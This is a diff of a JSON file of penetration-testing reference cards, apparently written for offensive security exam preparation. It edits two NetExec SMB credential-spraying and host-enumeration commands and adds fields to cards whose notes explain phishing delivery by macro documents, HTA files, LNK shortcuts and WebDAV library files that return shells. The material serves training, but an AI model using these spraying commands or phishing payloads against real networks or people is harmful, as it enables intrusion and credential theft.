   "id": "v4-tool-nmap",
@@ -26532,7 +26508,7 @@
     "explanation": "Valid? Admin? The one-line answer"
    },
    {
-    "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
     "explanation": "Spray one credential across the set and keep going after a hit"
    },
    {
@@ -26566,7 +26542,7 @@
     "explanation": "Command execution through MSSQL"
    },
    {
-    "cmd": "nxc smb $SUBNET -u '' -p '' --generate-hosts-file hosts",
+    "cmd": "nxc smb $ALL_IPS -u '' -p '' --generate-hosts-file hosts",
     "explanation": "Build /etc/hosts entries for the whole set"
    }
   ],
@@ -27450,7 +27426,8 @@
     "note": "Needs an elevated shell on the target. Not part of Kali - confirm you have a copy and a way to transfer it before exam day."
    }
   ],
-  "install": "hashid, hashcat, john, impacket, nxc and evil-winrm are available on Kali. mimikatz is not: check whether your install has a copy under /usr/share/windows-resources/ and otherwise obtain one before exam day, because it has to be transferred to the Windows target to run."
+  "install": "hashid, hashcat, john, impacket, nxc and evil-winrm are available on Kali. mimikatz is not: check whether your install has a copy under /usr/share/windows-resources/ and otherwise obtain one before exam day, because it has to be transferred to the Windows target to run.",
+  "seeAlso": null
  },
  {
   "id": "v3-ref-phish-office",
@@ -27509,7 +27486,8 @@
   "interpretation": "This whole technique depends on a user doing something, so the first question is whether such a user exists. In the course labs the simulated user is scripted to open attachments and enable content; on the exam, treat client-side attacks as in scope only where a target explicitly presents that scenario, and do not fire documents at machines on the assumption that someone is watching. Read the order of events off your own two terminals: no GET on the web server means the document was never opened or the macro never ran, while a GET with no connection back means the payload downloaded and then failed - antivirus, architecture mismatch, or a blocked outbound port. That is why 443 is a better listener port than a random high port. The macro must be in a format that can carry one and the user must enable content, so a .docx will not do. This card asserts that an msfvenom payload caught with a plain nc listener does not count against your one Metasploit allowance; that is the conservative reading of the restriction and it is the one to work with, but confirm the current wording in the official exam guide before you plan around it.",
   "conditional": {
    "when": "the target explicitly presents a client-side scenario - a mail service in scope, a stated or discovered user who opens attachments, and no other way in"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-ref-phish-hta",
@@ -27562,7 +27540,8 @@
   "interpretation": "The appeal here is that mshta.exe is present on Windows and signed by Microsoft, so nothing has to be installed and no Office application is needed. The cost is that the user has to open it: like every client-side route, this only applies where a target explicitly presents that scenario, and it is not something to try speculatively against a machine with no user in the picture. Read the two terminals in order - a GET with no shell means the HTA was fetched and the script inside it failed, usually PowerShell being blocked or the payload being caught, in which case the download-cradle variants in the guides are the thing to swap in. Note that the third command belongs on the target: typing it on Kali does nothing. Browsers will warn or refuse on an .hta link depending on configuration, so delivery as an attachment or over a share is often more reliable than a plain URL. You can read the generated file before sending it, and you should - it is text, and it tells you exactly what will run.",
   "conditional": {
    "when": "the target explicitly presents a client-side scenario and you have a way to put a link or file in front of a user"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-ref-phish-lnk",
@@ -27601,7 +27580,8 @@
   "interpretation": "Be clear about what is on this card: the command here does not generate a shortcut, it prints a note telling you to build one elsewhere, so do not expect a file afterwards. Shortcut files are built properly on Windows through the WScript.Shell COM object, which is what the guide snippet does, and the icon path in that snippet has to exist on the machine the user is on or the shortcut falls back to a generic icon and loses its disguise. Delivery is the real constraint: a .lnk does not survive most mail paths, which is why this technique is normally paired with a share the user browses to. As with every client-side route, it applies only where a target explicitly presents a user who will interact, and the shell only arrives if that user actually double-clicks.",
   "conditional": {
    "when": "the target explicitly presents a client-side scenario and you can place a file where a user will click it, typically over a share"
-  }
+  },
+  "seeAlso": null
  },
  {
   "id": "v3-ref-phish-lib",
@@ -27651,7 +27631,8 @@
   "conditional": {
    "when": "the target explicitly presents a client-side scenario and the user can reach your machine over SMB or WebDAV"
   },
-  "install": "wsgidav is not part of a stock Kali install - the first command installs it with pip3. On current Kali a system-wide pip install may be refused, in which case use pipx or a virtualenv. Set this up and test it before exam day."
+  "install": "wsgidav is not part of a stock Kali install - the first command installs it with pip3. On current Kali a system-wide pip install may be refused, in which case use pipx or a virtualenv. Set this up and test it before exam day.",
+  "seeAlso": null
  },
  {
   "id": "v3-ref-phish-email",
@@ -27713,6 +27694,7 @@
   ],
   "conditional": {
    "when": "an SMTP service is in scope and the target explicitly presents a user who reads mail"
-  }
+  },
+  "seeAlso": null
  }
 ]
